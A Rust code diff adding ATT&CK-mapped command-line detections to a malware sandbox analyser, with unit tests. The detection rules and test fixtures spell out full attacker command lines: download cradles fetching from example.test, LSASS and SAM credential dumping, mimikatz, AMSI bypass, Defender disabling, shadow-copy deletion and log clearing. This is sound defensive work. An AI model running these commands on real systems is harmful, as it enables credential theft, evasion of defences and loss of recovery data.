@@ -41,9 +41,10 @@ pub(super) fn analyze(
     persistence_entries(&mut findings, &mut seen, persistence);
     office_children(&mut findings, &mut seen, processes, &scope);
     encoded_powershell(&mut findings, &mut seen, processes, &scope);
-    dropped_executables(&mut findings, &mut seen, etw_events);
     ransomware(&mut findings, &mut seen, file_events);
     mass_file_changes(&mut findings, &mut seen, etw_events, file_events);
+    command_lines(&mut findings, &mut seen, processes, &scope);
+    dropped_executables(&mut findings, &mut seen, etw_events);
 
     findings
 }
@@ -174,7 +175,7 @@ fn encoded_powershell(
             continue;
         }
         let name = process.name.as_deref().unwrap_or("").to_ascii_lowercase();
-        if name != "powershell.exe" && name != "pwsh.exe" {
+        if !is_powershell(&name) {
             continue;
         }
         let command = process.command.as_deref().unwrap_or("");
@@ -189,6 +190,210 @@ fn encoded_powershell(
             format!("{} (pid {})", snippet(command, 160), process.pid),
         );
     }
+}
+
+fn command_lines(
+    findings: &mut Vec<BehaviorFinding>,
+    seen: &mut HashSet<String>,
+    processes: &[SandboxProcess],
+    scope: &HashSet<u32>,
+) {
+    for process in processes {
+        if !scope.contains(&process.pid) {
+            continue;
+        }
+        let name = process.name.as_deref().unwrap_or("").to_ascii_lowercase();
+        let command = process.command.as_deref().unwrap_or("");
+        let lower = command.to_ascii_lowercase();
+        if lower.is_empty() {
+            continue;
+        }
+        let detail = format!("{} (pid {})", snippet(command, 160), process.pid);
+
+        // Proxy execution: a signed Windows binary starts attacker content.
+        if name == "mshta.exe"
+            && (lower.contains("http://")
+                || lower.contains("https://")
+                || lower.contains("javascript:")
+                || lower.contains("vbscript:"))
+        {
+            push(
+                findings,
+                seen,
+                "T1218.005",
+                "Mshta proxy execution",
+                detail.clone(),
+            );
+        }
+        if name == "regsvr32.exe" && (lower.contains("/i:http") || lower.contains("scrobj.dll")) {
+            push(
+                findings,
+                seen,
+                "T1218.010",
+                "Regsvr32 proxy execution",
+                detail.clone(),
+            );
+        }
+        if name == "rundll32.exe" && lower.contains("javascript:") {
+            push(
+                findings,
+                seen,
+                "T1218.011",
+                "Rundll32 proxy execution",
+                detail.clone(),
+            );
+        }
+
+        // Ingress tool transfer and BITS jobs.
+        let downloads = (name == "certutil.exe"
+            && (lower.contains("-urlcache") || lower.contains("-verifyctl")))
+            || (name == "bitsadmin.exe" && lower.contains("/transfer"))
+            || (is_powershell(&name)
+                && [
+                    "downloadstring",
+                    "downloadfile",
+                    "invoke-webrequest",
+                    "invoke-restmethod",
+                    "net.webclient",
+                    "start-bitstransfer",
+                ]
+                .iter()
+                .any(|needle| lower.contains(needle)));
+        if downloads {
+            push(
+                findings,
+                seen,
+                "T1105",
+                "Ingress tool transfer",
+                detail.clone(),
+            );
+        }
+        if name == "certutil.exe" && (lower.contains("-decode") || lower.contains("-encode")) {
+            push(
+                findings,
+                seen,
+                "T1140",
+                "Deobfuscate or decode",
+                detail.clone(),
+            );
+        }
+        if name == "bitsadmin.exe" && (lower.contains("/create") || lower.contains("/addfile")) {
+            push(findings, seen, "T1197", "BITS job", detail.clone());
+        }
+        if name == "wmic.exe" && lower.contains("process call create") {
+            push(
+                findings,
+                seen,
+                "T1047",
+                "WMI process creation",
+                detail.clone(),
+            );
+        }
+
+        // Credential access.
+        let lsass_dump = (name == "procdump.exe" || name == "procdump64.exe")
+            && lower.contains("lsass")
+            || (name == "rundll32.exe"
+                && lower.contains("comsvcs.dll")
+                && lower.contains("minidump"))
+            || name == "mimikatz.exe"
+            || lower.contains("sekurlsa");
+        if lsass_dump {
+            push(
+                findings,
+                seen,
+                "T1003.001",
+                "LSASS memory credential dump",
+                detail.clone(),
+            );
+        }
+        if name == "reg.exe"
+            && lower.contains("save")
+            && [
+                "hklm\\sam",
+                "hklm\\security",
+                "hklm\\system",
+                "\\config\\sam",
+                "\\config\\security",
+                "\\config\\system",
+            ]
+            .iter()
+            .any(|hive| lower.contains(hive))
+        {
+            push(
+                findings,
+                seen,
+                "T1003.002",
+                "SAM or registry hive dump",
+                detail.clone(),
+            );
+        }
+        if name == "ntdsutil.exe" && (lower.contains("ifm") || lower.contains("create full")) {
+            push(
+                findings,
+                seen,
+                "T1003.003",
+                "NTDS credential dump",
+                detail.clone(),
+            );
+        }
+
+        // Defense evasion.
+        let defense_evasion = lower.contains("amsiutils")
+            || lower.contains("amsiinitfailed")
+            || (lower.contains("set-mppreference")
+                && [
+                    "disablerealtimemonitoring",
+                    "disableioavprotection",
+                    "disablescriptscanning",
+                    "disablebehaviormonitoring",
+                ]
+                .iter()
+                .any(|setting| lower.contains(setting)))
+            || (name == "sc.exe"
+                && lower.contains("windefend")
+                && (lower.contains(" stop") || lower.contains(" config")))
+            || lower.contains("disableantispyware");
+        if defense_evasion {
+            push(
+                findings,
+                seen,
+                "T1562.001",
+                "Impair defenses",
+                detail.clone(),
+            );
+        }
+
+        // Recovery inhibition and log clearing.
+        let recovery_inhibition =
+            (name == "vssadmin.exe" && lower.contains("delete") && lower.contains("shadows"))
+                || (name == "wbadmin.exe" && lower.contains("delete") && lower.contains("catalog"))
+                || (name == "bcdedit.exe" && lower.contains("recoveryenabled no"));
+        if recovery_inhibition {
+            push(
+                findings,
+                seen,
+                "T1490",
+                "Inhibit system recovery",
+                detail.clone(),
+            );
+        }
+        if (name == "wevtutil.exe" && lower.contains(" cl"))
+            || (is_powershell(&name) && lower.contains("clear-eventlog"))
+        {
+            push(
+                findings,
+                seen,
+                "T1070.001",
+                "Clear Windows event logs",
+                detail,
+            );
+        }
+    }
+}
+
+fn is_powershell(name: &str) -> bool {
+    name == "powershell.exe" || name == "pwsh.exe"
 }
 
 fn dropped_executables(
@@ -589,6 +794,235 @@ mod tests {
     }
 
     #[test]
+    fn proxy_execution_from_signed_binaries_is_observed() {
+        let processes = vec![
+            process(100, 0, "sample.exe", None),
+            process(
+                101,
+                100,
+                "mshta.exe",
+                Some("mshta.exe http://example.test/a.hta"),
+            ),
+            process(
+                102,
+                100,
+                "regsvr32.exe",
+                Some("regsvr32.exe /s /i:https://example.test/a.sct scrobj.dll"),
+            ),
+            process(
+                103,
+                100,
+                "rundll32.exe",
+                Some("rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \""),
+            ),
+        ];
+
+        let findings = analyze(&processes, Some(100), &[], &[], &[], &[]);
+
+        assert_eq!(
+            techniques(&findings),
+            vec!["T1218.005", "T1218.010", "T1218.011"]
+        );
+        assert!(findings[0].detail.contains("http://example.test/a.hta"));
+        assert!(findings[0].detail.contains("pid 101"));
+    }
+
+    #[test]
+    fn downloads_decoding_bits_and_wmi_are_observed() {
+        let processes = vec![
+            process(100, 0, "sample.exe", None),
+            process(
+                101,
+                100,
+                "certutil.exe",
+                Some("certutil.exe -urlcache -split -f http://example.test/a.exe a.exe"),
+            ),
+            process(
+                102,
+                100,
+                "bitsadmin.exe",
+                Some("bitsadmin.exe /transfer job http://example.test/a.exe C:\\a.exe"),
+            ),
+            process(
+                103,
+                100,
+                "powershell.exe",
+                Some(
+                    "powershell -c \"IEX (New-Object Net.WebClient).DownloadString('http://example.test/p.ps1')\"",
+                ),
+            ),
+            process(
+                104,
+                100,
+                "certutil.exe",
+                Some("certutil.exe -decode a.b64 a.exe"),
+            ),
+            process(105, 100, "bitsadmin.exe", Some("bitsadmin.exe /create job")),
+            process(
+                106,
+                100,
+                "wmic.exe",
+                Some("wmic.exe process call create \"cmd.exe /c calc\""),
+            ),
+        ];
+
+        let findings = analyze(&processes, Some(100), &[], &[], &[], &[]);
+
+        assert_eq!(
+            techniques(&findings),
+            vec!["T1105", "T1105", "T1105", "T1140", "T1197", "T1047"]
+        );
+    }
+
+    #[test]
+    fn credential_dumping_is_observed() {
+        let processes = vec![
+            process(100, 0, "sample.exe", None),
+            process(
+                101,
+                100,
+                "procdump64.exe",
+                Some("procdump64.exe -accepteula -ma lsass.exe C:\\lsass.dmp"),
+            ),
+            process(
+                102,
+                100,
+                "rundll32.exe",
+                Some(
+                    "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\lsass.dmp full",
+                ),
+            ),
+            process(
+                103,
+                100,
+                "reg.exe",
+                Some("reg.exe save HKLM\\SAM C:\\sam.hiv"),
+            ),
+            process(
+                104,
+                100,
+                "ntdsutil.exe",
+                Some("ntdsutil.exe \"ac i ntds\" \"ifm\" \"create full C:\\ntds\" q q"),
+            ),
+            process(
+                105,
+                100,
+                "mimikatz.exe",
+                Some("mimikatz.exe \"sekurlsa::logonpasswords\""),
+            ),
+        ];
+
+        let findings = analyze(&processes, Some(100), &[], &[], &[], &[]);
+
+        assert_eq!(
+            techniques(&findings),
+            vec![
+                "T1003.001",
+                "T1003.001",
+                "T1003.002",
+                "T1003.003",
+                "T1003.001"
+            ]
+        );
+    }
+
+    #[test]
+    fn defense_evasion_recovery_inhibition_and_log_clearing_are_observed() {
+        let processes = vec![
+            process(100, 0, "sample.exe", None),
+            process(
+                101,
+                100,
+                "powershell.exe",
+                Some(
+                    "powershell -c \"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')\"",
+                ),
+            ),
+            process(
+                102,
+                100,
+                "powershell.exe",
+                Some("powershell -c \"Set-MpPreference -DisableRealtimeMonitoring $true\""),
+            ),
+            process(103, 100, "sc.exe", Some("sc.exe stop WinDefend")),
+            process(
+                104,
+                100,
+                "vssadmin.exe",
+                Some("vssadmin.exe delete shadows /all /quiet"),
+            ),
+            process(
+                105,
+                100,
+                "wbadmin.exe",
+                Some("wbadmin.exe delete catalog -quiet"),
+            ),
+            process(
+                106,
+                100,
+                "bcdedit.exe",
+                Some("bcdedit.exe /set {default} recoveryenabled No"),
+            ),
+            process(107, 100, "wevtutil.exe", Some("wevtutil.exe cl Security")),
+        ];
+
+        let findings = analyze(&processes, Some(100), &[], &[], &[], &[]);
+
+        assert_eq!(
+            techniques(&findings),
+            vec![
+                "T1562.001",
+                "T1562.001",
+                "T1562.001",
+                "T1490",
+                "T1490",
+                "T1490",
+                "T1070.001"
+            ]
+        );
+    }
+
+    #[test]
+    fn benign_or_out_of_scope_commands_are_not_observed() {
+        let processes = vec![
+            process(100, 0, "sample.exe", None),
+            process(
+                101,
+                100,
+                "certutil.exe",
+                Some("certutil.exe -hashfile a.exe SHA256"),
+            ),
+            process(102, 100, "bitsadmin.exe", Some("bitsadmin.exe /list")),
+            process(103, 100, "vssadmin.exe", Some("vssadmin.exe list shadows")),
+            process(104, 100, "reg.exe", Some("reg.exe query HKLM\\SAM")),
+            process(105, 100, "sc.exe", Some("sc.exe query WinDefend")),
+            process(106, 100, "wevtutil.exe", Some("wevtutil.exe qe Security")),
+            process(
+                107,
+                100,
+                "mshta.exe",
+                Some("mshta.exe C:\\Users\\a\\local.hta"),
+            ),
+            process(
+                108,
+                100,
+                "powershell.exe",
+                Some("powershell -c \"Set-MpPreference -ExclusionPath C:\\Tools\""),
+            ),
+            process(
+                200,
+                0,
+                "vssadmin.exe",
+                Some("vssadmin.exe delete shadows /all /quiet"),
+            ),
+        ];
+
+        let findings = analyze(&processes, Some(100), &[], &[], &[], &[]);
+
+        assert!(findings.is_empty(), "{findings:?}");
+    }
+
+    #[test]
     fn a_dropped_executable_is_observed_from_the_attributed_trace() {
         let events = vec![
             etw("file-create", 5, "C:\\Sandbox\\evil.exe"),
@@ -799,5 +1233,22 @@ mod tests {
         let findings = analyze(&[], None, &events, &[], &[], &[]);
 
         assert_eq!(findings.len(), MAX_FINDINGS);
+    }
+
+    #[test]
+    fn ransomware_survives_a_full_drop_list() {
+        let mut events: Vec<SandboxEtwEvent> = (0..60)
+            .map(|index| etw("file-create", 5, &format!("C:\\Sandbox\\drop{index}.exe")))
+            .collect();
+        events.extend(
+            (0..30).map(|index| etw("file-delete", 5, &format!("C:\\Users\\a\\gone{index}.dat"))),
+        );
+        let files = vec![file("C:\\Users\\a\\Desktop\\@Please_Read_Me@.txt")];
+
+        let findings = analyze(&[], None, &events, &[], &[], &files);
+
+        assert_eq!(findings.len(), MAX_FINDINGS);
+        assert!(techniques(&findings).contains(&"T1486"));
+        assert!(techniques(&findings).contains(&"T1485"));
     }
 }
